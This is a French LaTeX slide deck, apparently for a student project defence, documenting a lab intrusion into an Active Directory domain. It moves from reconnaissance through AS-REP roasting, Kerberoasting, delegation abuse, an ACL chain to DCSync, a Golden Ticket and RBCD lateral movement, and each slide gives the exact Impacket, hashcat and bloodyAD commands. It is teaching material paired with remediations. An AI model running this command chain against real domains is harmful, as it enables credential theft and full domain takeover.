@@ -1,0 +1,642 @@
+% ════════════════════════════════════════════════════════════════════
+%  PARTIE 2 — L'INTRUSION
+%
+%  Structure : SEPT SERIES DE CINQ DIAPOSITIVES, une par attaque.
+%
+%  Pourquoi cinq et pas une. Une sortie de terminal posee sur une
+%  demi-colonne est illisible au videoprojecteur : les caracteres tombent
+%  sous la taille utile des que la salle depasse trois rangs. Chaque preuve
+%  a donc sa propre diapositive, en pleine largeur, avec au-dessus la
+%  commande exacte qui l'a produite et en dessous ce qu'elle montre.
+%
+%  Le gabarit d'une serie :
+%    1. le principe      — pourquoi le protocole le permet, sans capture
+%    2-4. trois preuves  — commande, sortie brute pleine largeur, lecture
+%    5. le bilan         — ce que cela prouve, et le correctif qui ferme
+%
+%  La macro \pas{n}{titre} affiche le reperage [n/5] : le jury sait
+%  toujours ou il en est dans la serie en cours.
+% ════════════════════════════════════════════════════════════════════
+
+\begin{frame}{L'hypothèse de départ}
+  \begin{columns}[T]
+    \begin{column}{0.48\textwidth}
+      \begin{block}{Ce dont nous disposons}
+        \small
+        Un seul compte : \cmd{j.martin}, commercial, \textbf{aucun
+        privilège}, aucune appartenance remarquable.
+      \end{block}
+      \vspace{4pt}
+      \footnotesize
+      C'est le scénario le plus courant en intrusion réelle : un
+      hameçonnage réussi sur un employé quelconque. Nous ne nous donnons
+      pas ce compte par facilité, mais parce que
+      \textbf{c'est le point de départ qu'il faut savoir défendre}.
+    \end{column}
+    \begin{column}{0.48\textwidth}
+      \begin{alertblock}{Ce que nous n'utilisons jamais}
+        \small
+        \begin{itemize}
+          \item Aucun mot de passe d'administrateur
+          \item Aucun accès à la console du contrôleur de domaine
+          \item Aucune faille logicielle, aucun correctif manquant
+          \item Aucune connaissance de l'annuaire au départ
+        \end{itemize}
+      \end{alertblock}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 1 — RECONNAISSANCE
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Reconnaissance : ce que l'on cherche}}
+  \small
+  Avant toute attaque, une seule question : \textbf{que voit-on, et avec
+  quel niveau d'accès ?} Deux postures, volontairement séparées dans les
+  preuves.
+  \vspace{6pt}
+  \begin{center}
+  \begin{tabular}{@{}p{3.1cm} p{5.0cm} p{5.0cm}@{}}
+    \toprule
+    \textbf{Posture} & \textbf{Ce qu'elle simule} & \textbf{Ce qu'on en attend} \\
+    \midrule
+    \textbf{A.} Anonyme & Un inconnu branché sur le réseau &
+      Le strict minimum : la découverte du domaine \\
+    \textbf{B.} Authentifiée & Un employé, ou un hameçonnage réussi &
+      Tout l'annuaire \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{6pt}
+  \begin{block}{Pourquoi cet écart est le premier résultat du projet}
+    \small
+    Il ne s'agit pas de montrer qu'on \emph{entre}. Il s'agit de montrer
+    que le passage d'« aucun accès » à « un compte quelconque » fait
+    basculer la totalité de la visibilité sur le domaine.
+  \end{block}
+\end{frame}
+
+\begin{frame}{\pas{2}{Reconnaissance : empreinte du contrôleur de domaine}}
+  \lacommande{nmap -sV -Pn -p 53,88,135,139,389,445,464,636,3268,3389 10.10.10.10}
+  \preuvepleine{02-reconnaissance/A2-nmap-dc01.png}{Les ports 88 (Kerberos),
+    389 (LDAP) et 445 (SMB) suffisent à identifier un contrôleur de domaine
+    Active Directory. \cmd{-Pn} est obligatoire : le pare-feu Windows ne
+    répond pas au ping.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Reconnaissance : sans identifiant, l'annuaire se tait}}
+  \lacommande{ldapsearch -x -LLL -H ldap://10.10.10.10 -b "DC=pfa,DC=local" '(objectClass=user)'}
+  \preuvepleine{02-reconnaissance/A4-ldap-enumeration-anonyme.png}{Le bind
+    anonyme est accepté, mais l'énumération est \textbf{refusée}. C'est le
+    comportement \emph{sain} attendu, et notre point de comparaison.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Reconnaissance : avec un compte, tout s'ouvre}}
+  \lacommande{ldapsearch -x -LLL -H ldap://10.10.10.10 -D "j.martin@pfa.local" -w '...' -b "DC=pfa,DC=local"}
+  \preuvepleine{02-reconnaissance/B2-liste-utilisateurs-31.png}{\att{31
+    comptes}, leurs fonctions, leurs services. Un compte \emph{sans aucun
+    privilège} suffit. Ce n'est pas une faille : c'est le fonctionnement
+    normal de LDAP.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Reconnaissance : les requêtes qui désignent les cibles}}
+  \lacommande{ldapsearch ... '(\&(objectCategory=person)(servicePrincipalName=*))'}
+  \preuvepleine{02-reconnaissance/B5-ldap-comptes-avec-spn.png}{\att{Quatre
+    comptes de service} porteurs d'un SPN.}
+  \vspace{-8pt}
+  \begin{center}\footnotesize
+    Deux requêtes du même type donnent les trois comptes sans
+    pré-authentification et la délégation. Ce sont exactement celles qu'un
+    administrateur devrait lancer chaque mois sur son propre annuaire.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 2 — AS-REP ROASTING
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{AS-REP Roasting : le principe}}
+  \begin{columns}[T]
+    \begin{column}{0.56\textwidth}
+      \small
+      La pré-authentification Kerberos oblige le client à prouver qu'il
+      connaît le mot de passe \emph{avant} que le contrôleur ne réponde.
+      \vspace{6pt}
+
+      Quand elle est désactivée, le contrôleur répond à
+      \textbf{n'importe qui} par un bloc chiffré avec la clé dérivée du
+      mot de passe du compte.
+      \vspace{6pt}
+
+      En chiffrement \cmd{etype 23} (RC4-HMAC), cette clé \textbf{est} le
+      condensat NT du mot de passe. Il ne reste qu'à casser hors ligne :
+      aucun contact avec le domaine, aucun compte verrouillé, aucune trace
+      d'échec d'authentification.
+    \end{column}
+    \begin{column}{0.40\textwidth}
+      \begin{alertblock}{Aucun identifiant requis}
+        \small
+        Cette attaque ne nécessite \textbf{même pas} \cmd{j.martin}. Il
+        suffit de connaître le nom d'un compte vulnérable, et Kerberos
+        permet de valider des noms anonymement.
+      \end{alertblock}
+      \vspace{4pt}
+      \footnotesize\color{ardoise}
+      Scénario vulnérable n\textsuperscript{o}~2 du laboratoire.
+    \end{column}
+  \end{columns}
+\end{frame}
+
+\begin{frame}{\pas{2}{AS-REP Roasting : valider des noms, anonymement}}
+  \lacommande{kerbrute userenum -{}-dc 10.10.10.10 -d pfa.local noms-probables.txt}
+  \preuvepleine{05-asrep/A6-kerbrute-enumeration.png}{Le KDC distingue
+    « utilisateur inconnu » de « mot de passe requis ». Aucun mot de passe
+    n'est tenté : \textbf{rien ne se verrouille}.}
+\end{frame}
+
+\begin{frame}{\pas{3}{AS-REP Roasting : la demande sans mot de passe}}
+  \lacommande{GetNPUsers.py pfa.local/ -usersfile utilisateurs.txt -no-pass -format hashcat -dc-ip 10.10.10.10}
+  \preuvepleine{05-asrep/01-getnpusers-1.png}{\att{Trois comptes} répondent.
+    Le contrôleur livre un bloc \cmd{\$krb5asrep\$23\$} à un interlocuteur
+    qui n'a rien prouvé.}
+\end{frame}
+
+\begin{frame}{\pas{4}{AS-REP Roasting : le cassage hors ligne}}
+  \lacommande{hashcat -m 18200 -a 0 hachages.txt rockyou.txt -{}-force}
+  \preuvepleine{05-asrep/02-hashcat-4-resultat-2-sur-3.png}{\att{2 mots de
+    passe sur 3} retrouvés avec un dictionnaire public. Le troisième
+    résiste : son mot de passe n'est pas dans le dictionnaire.}
+\end{frame}
+
+\begin{frame}{\pas{5}{AS-REP Roasting : le pivot est acquis}}
+  \lacommande{nxc ldap 10.10.10.10 -u l.fontaine -p Football1 -d pfa.local}
+  \preuvepleine{05-asrep/03-verif-acces-fontaine.png}{\cmd{l.fontaine} est
+    authentifié. C'est notre \textbf{compte pivot} : toute la suite part de
+    là.}
+  \vspace{-4pt}
+  \begin{center}\footnotesize
+    \textbf{Le correctif} : réactiver la pré-authentification. Une case à
+    cocher, qui supprime entièrement la réponse offerte à l'inconnu.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 3 — KERBEROASTING
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Kerberoasting : le principe}}
+  \begin{columns}[T]
+    \begin{column}{0.56\textwidth}
+      \small
+      Tout utilisateur \emph{authentifié} peut demander un ticket de
+      service pour n'importe quel SPN du domaine. C'est le fonctionnement
+      même de Kerberos : rien ne permet de refuser la demande.
+      \vspace{6pt}
+
+      Le ticket renvoyé est chiffré avec la clé du compte de service. Si ce
+      compte est un \textbf{compte utilisateur} dont le mot de passe a été
+      choisi par un humain, le cassage hors ligne redevient possible.
+    \end{column}
+    \begin{column}{0.40\textwidth}
+      \begin{block}{La différence avec l'AS-REP}
+        \small
+        L'AS-REP ne demande aucun identifiant, mais ne vise que les comptes
+        mal configurés.
+        \vspace{6pt}
+
+        Le Kerberoasting exige un compte, mais vise \textbf{tous} les
+        comptes de service --- une configuration par ailleurs légitime.
+      \end{block}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+\begin{frame}{\pas{2}{Kerberoasting : les comptes exposés}}
+  \lacommande{GetUserSPNs.py pfa.local/j.martin:'...' -dc-ip 10.10.10.10}
+  \preuvepleine{04-kerberoasting/01-getuserspns-liste.png}{\att{Quatre
+    comptes de service}, avec leur SPN et la date du dernier changement de
+    mot de passe --- souvent très ancienne.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Kerberoasting : les tickets extraits}}
+  \lacommande{GetUserSPNs.py pfa.local/j.martin:'...' -dc-ip 10.10.10.10 -request -outputfile tickets.txt}
+  \preuvepleine{04-kerberoasting/02-tickets-hash-1.png}{Un bloc
+    \cmd{\$krb5tgs\$23\$} par compte. Chacun fait environ \textbf{1800
+    caractères} : c'est le matériel du cassage.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Kerberoasting : le dictionnaire ne suffit pas}}
+  \lacommande{hashcat -m 13100 -a 0 tickets.txt rockyou.txt -{}-force}
+  \preuvepleine{04-kerberoasting/03-hashcat-4-resultat-2-sur-4.png}{\att{2
+    sur 4} seulement. Deux mots de passe ne sont pas des mots du
+    dictionnaire --- mais ils en sont \emph{dérivés}.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Kerberoasting : l'attaque hybride, et sa limite}}
+  \lacommande{hashcat -m 13100 -a 6 tickets.txt mots.txt '?d?d?d?d?s' -{}-force}
+  % La sortie « --show », qui porte pourtant les mots de passe en clair, est
+  % un mur de 1800 caracteres par ligne : illisible au videoprojecteur. Le
+  % bloc d'etat dit la meme chose -- Recovered 3/4 -- et se lit a dix metres.
+  \preuvepleine{04-kerberoasting/04-hashcat-hybride-4-resultat-3-sur-4.png}%
+    {\att{Recovered : 3/4} en \textbf{19 secondes}, sans carte graphique.}
+  \vspace{-6pt}
+  \begin{center}\footnotesize
+    Le mode hybride ajoute quatre chiffres et un symbole à chaque mot du
+    dictionnaire : \cmd{Sunshine1} et \cmd{Pfa2026!} tombent.
+    \ok{Le quatrième résiste} --- mot de passe long et aléatoire.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  CHARNIÈRE — BLOODHOUND ET LES DEUX VOIES
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{BloodHound : voir le domaine comme un graphe}
+  \begin{columns}[T]
+    \begin{column}{0.44\textwidth}
+      \small
+      Les droits d'Active Directory ne forment pas une liste : ils forment
+      un \textbf{graphe orienté}. Un droit anodin, composé avec un autre
+      droit anodin, produit un chemin.
+      \vspace{8pt}
+
+      \begin{block}{Ce que le graphe révèle}
+        \small
+        Deux chemins \textbf{indépendants} partent de \cmd{l.fontaine}.
+        Les fermer tous les deux demande deux correctifs différents.
+      \end{block}
+    \end{column}
+    \begin{column}{0.52\textwidth}
+      \begin{center}
+        \setlength{\fboxsep}{0pt}\setlength{\fboxrule}{0.5pt}%
+        \fcolorbox{griscadre}{white}{%
+          \includegraphics[width=\linewidth, height=0.58\textheight,
+            keepaspectratio]{03-bloodhound/01-collecte-bloodhound-ce.png}}
+      \end{center}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+\begin{frame}{Deux voies, un seul secret}
+  \begin{center}
+  \resizebox{0.97\textwidth}{!}{%
+  \begin{tikzpicture}[
+      n/.style={rectangle, rounded corners=2pt, draw=ardoise, fill=gristres,
+                minimum height=0.85cm, align=center, font=\scriptsize,
+                inner sep=4pt},
+      cible/.style={n, draw=rouge, line width=1pt, fill=white},
+      f/.style={-{Stealth[length=2.6mm]}, line width=0.9pt, draw=ardoise}]
+
+    \node[n] (jm) {\textbf{j.martin}\\aucun privilège};
+    \node[n, right=1.2cm of jm] (lf) {\textbf{l.fontaine}\\compte pivot};
+
+    \node[n, above right=0.4cm and 1.4cm of lf] (sw) {\textbf{svc\_web}\\délégation};
+    \node[n, below right=0.4cm and 1.4cm of lf] (gh) {\textbf{GG\_Helpdesk}\\GenericAll};
+
+    \node[n, right=1.3cm of sw] (s4u) {S4U2Self\\+ S4U2Proxy\\\textit{Administrator}};
+    \node[n, right=1.3cm of gh] (acl) {réinitialisation\\+ WriteDacl};
+
+    \node[cible, right=1.3cm of $(s4u)!0.5!(acl)$] (krb)
+      {\textbf{DCSync}\\\cmd{krbtgt}};
+
+    \draw[f] (jm) -- node[above, font=\tiny] {AS-REP} (lf);
+    \draw[f] (lf) -- node[above left, font=\tiny, inner sep=1pt] {Kerberoasting} (sw);
+    \draw[f] (lf) -- node[below left, font=\tiny, inner sep=1pt] {ACL} (gh);
+    \draw[f] (sw) -- (s4u);
+    \draw[f] (gh) -- (acl);
+    \draw[f] (s4u) -- (krb);
+    \draw[f] (acl) -- (krb);
+
+    \node[font=\scriptsize\bfseries, text=marine, above=0.12cm of sw.north]
+      {Voie 1 : délégation};
+    \node[font=\scriptsize\bfseries, text=marine, below=0.12cm of acl.south]
+      {Voie 2 : chaîne d'ACL};
+  \end{tikzpicture}}
+  \end{center}
+
+  \begin{block}{Pourquoi deux voies, et pas une}
+    \small
+    Les deux aboutissent au \textbf{même} condensat du compte
+    \cmd{krbtgt} --- le secret qui signe tous les tickets du domaine. Un
+    correctif qui ne ferme qu'une voie ne protège de rien. C'est l'argument
+    central du chapitre sur le durcissement.
+  \end{block}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 4 — VOIE 1, DÉLÉGATION CONTRAINTE
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Voie 1 : la délégation contrainte, le principe}}
+  \small
+  \cmd{svc\_web} est autorisé à se faire passer pour un utilisateur auprès
+  d'un service donné. Avec la \textbf{transition de protocole}, il peut le
+  faire \emph{sans} que l'utilisateur se soit jamais authentifié.
+  \vspace{6pt}
+  \begin{center}
+  \begin{tabular}{@{}c p{4.2cm} p{7.2cm}@{}}
+    \toprule
+    \textbf{\#} & \textbf{Extension Kerberos} & \textbf{Ce qu'elle permet} \\
+    \midrule
+    1 & \cmd{S4U2Self} &
+      Obtenir un ticket \textbf{au nom de n'importe qui}, pour soi-même \\
+    2 & \cmd{S4U2Proxy} &
+      Présenter ce ticket au service cible, qui l'accepte \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{6pt}
+  \begin{alertblock}{Le domaine n'a rien à refuser}
+    \small
+    Chaque étape est \textbf{conforme au protocole}. Aucun journal
+    d'erreur, aucun échec d'authentification : du point de vue du
+    contrôleur, un service applicatif fait son travail.
+  \end{alertblock}
+\end{frame}
+
+\begin{frame}{\pas{2}{Voie 1 : le ticket du compte de service}}
+  \lacommande{getTGT.py pfa.local/svc\_web:'Sunshine1' -dc-ip 10.10.10.10}
+  \preuvepleine{06-acl/01-getTGT-svc-web.png}{Le mot de passe cassé à
+    l'étape précédente donne un TGT valide. Rien d'anormal ici : c'est une
+    authentification légitime.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Voie 1 : usurper l'administrateur}}
+  \lacommande{getST.py -spn cifs/dc01.pfa.local -impersonate Administrator -k -no-pass pfa.local/svc\_web}
+  \preuvepleine{06-acl/02-getST-s4u2proxy-administrator.png}{Un ticket de
+    service \att{au nom d'Administrator}, délivré par le contrôleur
+    lui-même, sans qu'Administrator ait rien fait.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Voie 1 : la réplication de l'annuaire}}
+  \lacommande{secretsdump.py -k -no-pass -just-dc-user krbtgt dc01.pfa.local}
+  \preuvepleine{06-acl/03-dcsync-krbtgt.png}{Le condensat du compte
+    \att{krbtgt}. À partir d'ici, le domaine est compromis de façon
+    permanente.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Voie 1 : ce que cela prouve}}
+  \begin{columns}[T]
+    \begin{column}{0.47\textwidth}
+      \begin{alertblock}{Le constat}
+        \small
+        Trois commandes séparent un mot de passe de service faible du
+        contrôle total du domaine. Aucune n'est une « attaque » au sens
+        technique : ce sont des appels Kerberos réguliers.
+      \end{alertblock}
+    \end{column}
+    \begin{column}{0.49\textwidth}
+      \begin{block}{Les correctifs}
+        \small
+        \begin{itemize}
+          \item Supprimer la délégation si elle n'est pas nécessaire
+          \item Sinon, interdire la \textbf{transition de protocole}
+          \item Marquer les comptes sensibles comme non délégables
+          \item Mot de passe de service long et aléatoire, AES imposé
+        \end{itemize}
+      \end{block}
+    \end{column}
+  \end{columns}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 5 — VOIE 2, CHAÎNE D'ACL
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Voie 2 : la chaîne d'ACL, le principe}}
+  \small
+  Quatre sauts conçus, dont un qui \textbf{n'en est pas un} :
+  \vspace{4pt}
+  \begin{center}
+  \scriptsize
+  \begin{tabular}{@{}c p{6.0cm} p{6.6cm}@{}}
+    \toprule
+    \textbf{\#} & \textbf{Droit abusé} & \textbf{Effet réel} \\
+    \midrule
+    1 & \cmd{GenericAll} sur \cmd{GG\_Helpdesk} &
+      Le contrôle total d'un groupe \emph{équivaut} à l'appartenance \\
+    2 & \cmd{ForceChangePassword} sur \cmd{t.dubois} &
+      Mot de passe réinitialisé, sans connaître l'ancien \\
+    3 & \cmd{WriteDacl} sur \cmd{GG\_IT\_Admins} &
+      \att{Aucun --- \cmd{t.dubois} en était déjà membre} \\
+    4 & \cmd{DS-Replication-Get-Changes} &
+      Réplication de l'annuaire : \cmd{krbtgt} \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{2pt}
+  \begin{block}{Un constat d'audit que nous assumons}
+    \small
+    Le saut 3 est \textbf{redondant} : le script de construction plaçait
+    déjà \cmd{t.dubois} dans le groupe cible. Nous l'avons découvert en
+    lisant nos propres traces, pas en relisant notre intention. La chaîne
+    reste exploitable en trois sauts.
+  \end{block}
+\end{frame}
+
+\begin{frame}{\pas{2}{Voie 2 : trier ce qui est réellement inscriptible}}
+  \lacommande{bloodyAD -{}-host 10.10.10.10 -d pfa.local -u l.fontaine -p Football1 get writable}
+  \preuvepleine{06-acl/11-bloodyad-writable-synthese.png}{\textbf{La majorité
+    de ce que l'outil remonte n'est pas une vulnérabilité} : les dizaines
+    d'attributs inscriptibles sur sa propre fiche sont accordés par Active
+    Directory à tout utilisateur depuis Windows 2000.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Voie 2 : saut 1, s'ajouter au groupe de support}}
+  \lacommande{bloodyAD ... add groupMember GG\_Helpdesk l.fontaine}
+  \preuvepleine{06-acl/13-verif-membres-helpdesk.png}{\cmd{l.fontaine} est
+    désormais membre. Le contrôle total sur un groupe \emph{est}
+    l'appartenance : rien n'empêche le titulaire du droit de s'y inscrire.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Voie 2 : saut 2, réinitialiser un compte privilégié}}
+  \lacommande{bloodyAD ... set password t.dubois 'Pfa-Lab-Dubois-2026!'}
+  \preuvepleine{06-acl/15-verif-auth-dubois.png}{Le mot de passe est changé
+    \textbf{sans connaître l'ancien}, puis validé. C'est exactement ce que
+    fait un technicien de support --- et c'est pourquoi la détection est
+    difficile.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Voie 2 : saut 4, la réplication}}
+  \lacommande{secretsdump.py -just-dc-user krbtgt pfa.local/l.fontaine:'Football1'@10.10.10.10}
+  \preuvepleine{06-acl/18-saut4-dcsync-fontaine.png}{\att{Le même condensat
+    krbtgt} que par la voie 1. Deux chemins indépendants, un seul secret.}
+  \vspace{-4pt}
+  \begin{center}\footnotesize
+    \textbf{Le correctif} : déléguer une \emph{action} --- réinitialiser un
+    mot de passe --- et jamais un \emph{contrôle total}.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 6 — GOLDEN TICKET
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Golden Ticket : le principe}}
+  \small
+  Le compte \cmd{krbtgt} signe \textbf{tous} les tickets du domaine. Qui
+  détient son condensat peut forger un TGT arbitraire : n'importe quel
+  utilisateur, n'importe quels groupes --- y compris un compte
+  \textbf{qui n'existe pas}.
+  \vspace{6pt}
+  \begin{center}
+  \begin{tabular}{@{}p{5.8cm} p{7.2cm}@{}}
+    \toprule
+    \textbf{Ce qui ne révoque PAS le ticket} & \textbf{Ce qui le révoque} \\
+    \midrule
+    Changer le mot de passe d'Administrator &
+      Changer celui de \cmd{krbtgt} \textbf{deux fois} \\
+    Désactiver ou supprimer le compte usurpé &
+      (une seule rotation ne suffit pas : l'ancienne clé reste acceptée) \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{6pt}
+  \begin{alertblock}{C'est le vrai coût d'une compromission de domaine}
+    \small
+    Rétablir la confiance impose une double rotation de \cmd{krbtgt}, qui
+    invalide au passage tous les tickets légitimes en circulation.
+  \end{alertblock}
+\end{frame}
+
+\begin{frame}{\pas{2}{Golden Ticket : forger un compte inexistant}}
+  \lacommande{ticketer.py -nthash 97abbed5... -domain-sid S-1-5-21-... -domain pfa.local inexistant}
+  \preuvepleine{06-acl/20-golden-ticket-forge-et-compte-inexistant.png}{Le
+    ticket est produit hors ligne, \textbf{sans contacter le contrôleur}.
+    Le compte \cmd{inexistant} n'est dans aucun annuaire.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Golden Ticket : le ticket est accepté}}
+  \lacommande{secretsdump.py -k -no-pass -just-dc-user Administrator dc01.pfa.local}
+  \preuvepleine{06-acl/21-golden-ticket-dcsync-administrator.png}{Le
+    contrôleur accepte un ticket signé pour un compte qui n'existe pas, et
+    réplique le condensat d'\att{Administrator}.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Golden Ticket : ce qui n'a PAS fonctionné}}
+  \lacommande{getST.py -spn cifs/ws02.pfa.local -impersonate Administrator (avec le ticket forgé)}
+  \preuvepleine{07-lateral/04-getst-echec-tgt-revoked.png}{\att{KDC\_ERR\_TGT\_REVOKED}.
+    La validation \cmd{PAC\_REQUESTOR}, introduite par Microsoft en novembre
+    2022, vérifie que le compte existe \emph{réellement} dans l'annuaire.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Golden Ticket : pourquoi nous gardons cet échec}}
+  \vfill
+  \begin{center}
+    \begin{minipage}{0.84\textwidth}
+      \small
+      Le même ticket forgé \textbf{réussit} le DCSync et \textbf{échoue}
+      sur S4U2Self. Ce n'est pas une erreur de manipulation : c'est une
+      contre-mesure réelle, livrée par Microsoft, qui limite la portée d'un
+      Golden Ticket aux comptes existants.
+      \vspace{10pt}
+
+      Un rapport qui ne montrerait que les commandes ayant réussi serait
+      une démonstration, pas un audit. \textbf{Un échec expliqué vaut mieux
+      qu'un succès arrangé} --- et celui-ci nous a appris une limite que
+      nous ne connaissions pas.
+    \end{minipage}
+  \end{center}
+  \vfill
+  \begin{center}\footnotesize\color{ardoise}
+    Documenté dans le rapport sous la référence KB5020805.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+%  SÉRIE 7 — MOUVEMENT LATÉRAL RBCD
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{\pas{1}{Mouvement latéral : le principe de la RBCD}}
+  \small
+  La \textbf{délégation contrainte basée sur les ressources} inverse la
+  logique : ce n'est plus l'administrateur du domaine qui autorise un
+  service à déléguer, c'est \textbf{la ressource cible} qui désigne qui
+  peut agir en son nom.
+  \vspace{6pt}
+  \begin{center}
+  \begin{tabular}{@{}p{6.0cm} p{7.0cm}@{}}
+    \toprule
+    \textbf{Ce qu'il faut} & \textbf{Où on l'obtient} \\
+    \midrule
+    Un compte de \emph{machine} sous contrôle &
+      \cmd{ms-DS-MachineAccountQuota} vaut \att{10} par défaut \\
+    Le droit d'écrire sur l'objet de WS02 &
+      Donné par la chaîne d'ACL précédente \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{6pt}
+  \begin{alertblock}{La valeur par défaut est le problème}
+    \small
+    Personne n'a « posé » ce quota à 10 : c'est la valeur livrée par
+    Microsoft. Tout utilisateur du domaine peut créer dix comptes
+    d'ordinateur, sans aucun privilège.
+  \end{alertblock}
+\end{frame}
+
+\begin{frame}{\pas{2}{Mouvement latéral : vérifier le quota}}
+  \lacommande{nxc ldap 10.10.10.10 -u l.fontaine -p Football1 -d pfa.local -M maq}
+  \preuvepleine{07-lateral/01-machine-account-quota.png}{Le quota est
+    confirmé à \att{10}. Le prérequis de toute l'attaque tient dans cette
+    seule ligne.}
+\end{frame}
+
+\begin{frame}{\pas{3}{Mouvement latéral : créer son propre ordinateur}}
+  \lacommande{addcomputer.py pfa.local/l.fontaine:'Football1' -computer-name 'EVIL\$' -computer-pass '...'}
+  \preuvepleine{07-lateral/02-addcomputer-evil.png}{Un compte machine
+    \cmd{EVIL\$} rejoint le domaine. Il n'y a aucune machine derrière ---
+    seulement une identité que nous contrôlons.}
+\end{frame}
+
+\begin{frame}{\pas{4}{Mouvement latéral : un seul outil ne suffit pas à conclure}}
+  \lacommande{rbcd.py ... \quad puis \quad bloodyAD ... add rbcd 'WS02\$' 'EVIL\$'}
+  \preuvepleine{07-lateral/03-rbcd-impacket-echec-md4.png}{Impacket échoue
+    sur une erreur de bibliothèque cryptographique. \textbf{L'attaque n'est
+    pas bloquée pour autant} : \cmd{bloodyAD} écrit le même attribut et
+    réussit.}
+\end{frame}
+
+\begin{frame}{\pas{5}{Mouvement latéral : les secrets de WS02}}
+  \lacommande{getST.py -spn cifs/ws02.pfa.local -impersonate Administrator \quad puis \quad secretsdump.py}
+  \preuvepleine{07-lateral/07-secretsdump-ws02-et-sid-evil.png}{Contrôle
+    complet de WS02, depuis un compte que nous avons créé nous-mêmes.}
+  \vspace{-4pt}
+  \begin{center}\footnotesize
+    \textbf{Le correctif} : \cmd{ms-DS-MachineAccountQuota} à \ok{0}. Créer
+    un compte machine est un acte d'administration.
+  \end{center}
+\end{frame}
+
+% ──────────────────────────────────────────────────────────────────
+
+\begin{frame}{La campagne, vue d'ensemble}
+  \small
+  Huit phases, rejouables à l'identique, chacune produisant sa trace
+  horodatée. Aucune ne code un identifiant en dur : chacune \textbf{écrit}
+  ce qu'elle a extrait, les suivantes le \textbf{lisent}.
+  \vspace{4pt}
+  \begin{center}
+  \scriptsize
+  \begin{tabular}{@{}c p{6.2cm} c p{3.6cm}@{}}
+    \toprule
+    \textbf{\#} & \textbf{Phase} & \textbf{État} & \textbf{Butin produit} \\
+    \midrule
+    1 & Reconnaissance                       & \ok{RÉUSSIE} & liste des comptes \\
+    2 & AS-REP Roasting                      & \ok{RÉUSSIE} & \cmd{l.fontaine} \\
+    3 & Kerberoasting                        & \ok{RÉUSSIE} & \cmd{svc\_web} \\
+    4 & Délégation contrainte (voie 1)       & \ok{RÉUSSIE} & \cmd{krbtgt} \\
+    5 & Chaîne d'ACL vers DCSync (voie 2)    & \ok{RÉUSSIE} & \cmd{krbtgt} \\
+    6 & Golden Ticket                        & \ok{RÉUSSIE} & ticket forgé \\
+    7 & Mouvement latéral RBCD               & \ok{RÉUSSIE} & secrets de WS02 \\
+    8 & Cartographie BloodHound              & \ok{RÉUSSIE} & graphe complet \\
+    \bottomrule
+  \end{tabular}
+  \end{center}
+  \vspace{4pt}
+  \begin{center}\small
+    \textbf{8 / 8 --- 2 min 35 s} sur l'état \cmd{20-vulnerable}.
+  \end{center}
+\end{frame}
